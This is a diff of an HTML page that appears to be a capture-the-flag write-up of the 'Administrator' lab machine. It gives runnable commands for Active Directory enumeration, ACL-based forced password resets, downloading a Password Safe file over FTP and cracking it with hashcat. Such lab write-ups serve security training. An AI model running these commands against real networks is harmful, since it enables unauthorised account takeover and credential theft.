@@ -1288,20 +1288,19 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <p>Port &amp; Service Scan</p>
 <p>A full TCP service/version scan against the target Domain Controller reveals open ports including 21 (FTP), 53 (DNS), 88 (Kerberos), 135 (MSRPC), 139 (NetBIOS), 389 (LDAP), 445 (SMB), 3268 (Global Catalog), and 5985 (WinRM), along with dynamic RPC/WCF ports:</p>
 <p>Bash</p>
-<p>nmap -sVC --version-all -T4 -Pn -vv -oA ./nmap/full_tcp_scan -p 21,53,88,135,139,389,445,464,593,636,3268,3269,5985,9389,47001,49664-49668,61892,62306,62311,62322,62336,62369 &lt;TARGET_IP&gt;</p>
+<pre class="term"><code><span class="p">$</span> nmap -sVC --version-all -T4 -Pn -vv -oA ./nmap/full_tcp_scan -p 21,53,88,135,139,389,445,464,593,636,3268,3269,5985,9389,47001,49664-49668,61892,62306,62311,62322,62336,62369 &lt;TARGET_IP&gt;</code></pre>
 <p>DNS &amp; Anonymous Checks</p>
 <p>DNS queries (dnsrecon and gobuster dns) identify dc.administrator.htb and msdcs records, while zone transfer (AXFR) is refused:</p>
 <p>Bash</p>
 <pre class="term"><code><span class="p">$</span> dnsrecon -n &lt;TARGET_IP&gt; -d administrator.htb</code></pre>
-<p>gobuster dns -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -d administrator.htb -r &lt;TARGET_IP&gt;</p>
+<pre class="term"><code><span class="p">$</span> gobuster dns -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 -d administrator.htb -r &lt;TARGET_IP&gt;</code></pre>
 <p>Unauthenticated/guest checks on FTP (21) and SMB (445) return login failures, disabled guest access, or STATUS_ACCESS_DENIED on shares and RID/user enumeration:</p>
 <p>Bash</p>
 <pre class="term"><code><span class="p">$</span> ftp -A ftp://anonymous:''@&lt;TARGET_IP&gt;
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u '' -p '' --shares
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u '' -p '' --rid-brute</code></pre>
 <p>Plaintext</p>
-<p>[Attacker] --(FTP anon / SMB null/guest)--&gt; [DC :21, :445]</p>
-<table><thead><tr><th></th></tr></thead><tbody></tbody></table>
+<pre class="term"><code>[Attacker] --(FTP anon / SMB null/guest)--&gt; [DC :21, :445]</code></pre>
 <pre class="term"><code>+-- DNS (dnsrecon / gobuster) -------------&gt;+
 |
 +-- Result: Access Denied / Disabled / No Zone Transfer</code></pre>
@@ -1309,7 +1308,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <p>Starting from the initial credentials (Olivia:################), we sync system time with the DC so Kerberos authentication succeeds, configure /etc/krb5.conf, and dump domain information with ldeep and bloodhound-python:</p>
 <p>Bash</p>
 <pre class="term"><code><span class="p">$</span> sudo ntpdate -u &lt;TARGET_IP&gt;</code></pre>
-<p>mkdir -p ldeep &amp;&amp; ldeep ldap -u "Olivia" -p "################" -d "administrator.htb" -s ldap://&lt;TARGET_IP&gt; all ldeep/</p>
+<pre class="term"><code><span class="p">$</span> mkdir -p ldeep &amp;&amp; ldeep ldap -u "Olivia" -p "################" -d "administrator.htb" -s ldap://&lt;TARGET_IP&gt; all ldeep/</code></pre>
 <pre class="term"><code><span class="p">$</span> bloodhound-python -d administrator.htb -ns &lt;TARGET_IP&gt; -c all --zip -u "Olivia" -p "################"</code></pre>
 <p>From group and ACL analysis:</p>
 <pre class="term"><code>olivia, michael, and emily belong to Remote Management Users.</code></pre>
@@ -1327,8 +1326,9 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <pre class="term"><code><span class="p">$</span> net rpc password "benjamin" "&lt;NEW_PASSWORD&gt;" -U "administrator.htb/Michael%&lt;NEW_PASSWORD&gt;" -S "&lt;TARGET_IP&gt;"
 <span class="p">$</span> nxc smb &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --shares</code></pre>
 <p>Plaintext</p>
-<p>Olivia (GenericAll)</p>
-<table><thead><tr><th>-- Targeted Kerberoast -----&gt; [Ticket obtained, no crack]</th></tr></thead><tbody><tr><td>-- Shadow Credentials (PKINIT) -&gt; [KDC_ERR_PADATA_TYPE_NOSUPP / No ADCS]</td></tr></tbody></table>
+<pre class="term"><code>Olivia (GenericAll)
+-- Targeted Kerberoast -----&gt; [Ticket obtained, no crack]
+-- Shadow Credentials (PKINIT) -&gt; [KDC_ERR_PADATA_TYPE_NOSUPP / No ADCS]</code></pre>
 <pre class="term"><code>+-- Password Reset (SMB/RPC) --&gt; [Success: michael]
 |
 +-- Force Change Password --&gt; [Success: benjamin]</code></pre>
@@ -1336,7 +1336,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <p>Listing FTP (21) as benjamin uncovers Backup.psafe3 (a Password Safe v3 database). We mirror it locally with lftp and crack the master password with hashcat (-m 5200):</p>
 <p>Bash</p>
 <pre class="term"><code><span class="p">$</span> nxc ftp &lt;TARGET_IP&gt; -u "benjamin" -p "&lt;NEW_PASSWORD&gt;" --ls</code></pre>
-<p>mkdir -p loot/ftp &amp;&amp; lftp &lt;TARGET_IP&gt; -u "benjamin,&lt;NEW_PASSWORD&gt;" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'</p>
+<pre class="term"><code><span class="p">$</span> mkdir -p loot/ftp &amp;&amp; lftp &lt;TARGET_IP&gt; -u "benjamin,&lt;NEW_PASSWORD&gt;" -e 'set ftp:list-options -a; mirror . ./loot/ftp --parallel=40 --only-newer; bye'</code></pre>
 <pre class="term"><code><span class="p">$</span> file loot/ftp/Backup.psafe3
 <span class="p">$</span> hashcat loot/ftp/Backup.psafe3 /opt/wordlists/rockyou.txt -m 5200</code></pre>
 <p>Exporting the database entries and extracting username:password pairs yields credentials for multiple users (including alexander, emily, and emma):</p>
